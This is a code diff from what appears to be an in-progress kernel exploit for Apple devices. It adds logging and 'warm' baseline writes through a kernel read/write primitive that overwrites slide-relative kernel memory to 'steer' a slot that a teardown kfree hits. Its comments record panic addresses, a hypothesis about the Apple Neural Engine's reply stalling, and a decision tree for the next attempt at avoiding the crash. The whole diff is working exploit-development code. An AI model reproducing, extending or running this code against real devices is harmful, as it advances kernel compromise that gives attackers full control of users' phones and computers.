@@ -114,6 +114,39 @@ static const uint16_t kSmearProbeWindows[] = {
 static const uint16_t kSmearSlotSteerQwords[] = {0x1e0, 0x1e8, 0x1f0};
 static const int64_t kSmearSlotSteerOffset = 0x1000;  // base-relative
 
+// Baseline expected value for one qword (0 when no baseline entry matches).
+static uint64_t KRWSmearExpectedQword(uint64_t base, uint64_t qwordOffset) {
+    for (size_t entry = 0;
+         entry < sizeof(kSmearBaseline) / sizeof(kSmearBaseline[0]);
+         ++entry) {
+        const KRWSmearBaselineEntry *baseline = &kSmearBaseline[entry];
+        if (baseline->offset != qwordOffset) continue;
+        return baseline->slideRelative
+            ? (uint64_t)(base + baseline->value)
+            : (uint64_t)baseline->value;
+    }
+    return 0;
+}
+
+// beta60 -- warm-then-steer, with hang-naming emits. The bomb (panics
+// 180724/181403/181756: kfree or aperture, victim x8=slide+0xb887558,
+// pc-link 0x8d22b24, task aned) fires at PROBE-PHASE-START +~30-50 s in
+// every run -- the carrier-prep orphans' idle teardown, no window position
+// outruns it. Beta59's first probe-phase write was the 0x1e0 steer and it
+// HUNG 30 s (no SLOT-STEER line, then the panic); beta57's baseline-valued
+// write to the same qword succeeded. Hypothesis: writing a NEW value into
+// a live slot starves the engine's reply; writing the same value back is a
+// no-op. Beta60: two known-good baseline writes at 0x060 first (proves the
+// write path), then the steer, every write bracketed by pre/post emits so a
+// hang names itself. Verdict tree:
+//  - steer lines ok, next panic victim slide+0xb888300 -> LIVE slot,
+//    steer it to a kfree-safe chunk next;
+//  - steer lines ok, victim slide+0xb887558 -> load-time copy in the
+//    program resource -> kext table walk;
+//  - hang on the first steer line -> live-slot writes starve the reply;
+//    steer must go somewhere else (slot target, or after the bomb).
+static const uint16_t kSmearWarmQwords[] = {0x060, 0x068};
+
 static const KRWSmearBaselineEntry kSmearBaseline[] = {
     {0x0d8, 0x0f8, 1},          {0x0e0, 0x0f8, 1},
     {0x128, 0x20000, 0},        {0x140, 0x178, 1},
@@ -1260,11 +1293,27 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     // slide+0xb888300 = teardown kfree's the LIVE slot (steerable);
     // slide+0xb887558 = a load-time copy in the program resource (kext
     // walk); no panic = disarmed.
+    for (size_t warm = 0;
+         warm < sizeof(kSmearWarmQwords) / sizeof(kSmearWarmQwords[0]);
+         ++warm) {
+        uint64_t warmValue = KRWSmearExpectedQword(base, kSmearWarmQwords[warm]);
+        [self emit:[NSString stringWithFormat:@"KRW SMEAR WARM +0x%03x ->",
+                   (unsigned)kSmearWarmQwords[warm]]];
+        NSError *warmError = nil;
+        BOOL warmOK = [self write64ExactAtAddress:base + kSmearWarmQwords[warm]
+                                            value:warmValue error:&warmError];
+        [self emit:[NSString stringWithFormat:@"KRW SMEAR WARM +0x%03x %@",
+                   (unsigned)kSmearWarmQwords[warm],
+                   warmOK ? @"ok" : @"failed"]];
+        (void)warmError;
+    }
     for (size_t steer = 0;
          steer < sizeof(kSmearSlotSteerQwords) /
                  sizeof(kSmearSlotSteerQwords[0]);
          ++steer) {
         uint64_t steerValue = base + (uint64_t)kSmearSlotSteerOffset;
+        [self emit:[NSString stringWithFormat:@"KRW SMEAR SLOT-STEER "
+                          @"+0x%03zx ->", (size_t)kSmearSlotSteerQwords[steer]]];
         NSError *steerError = nil;
         BOOL steerOK = [self write64ExactAtAddress:
                 base + kSmearSlotSteerQwords[steer]
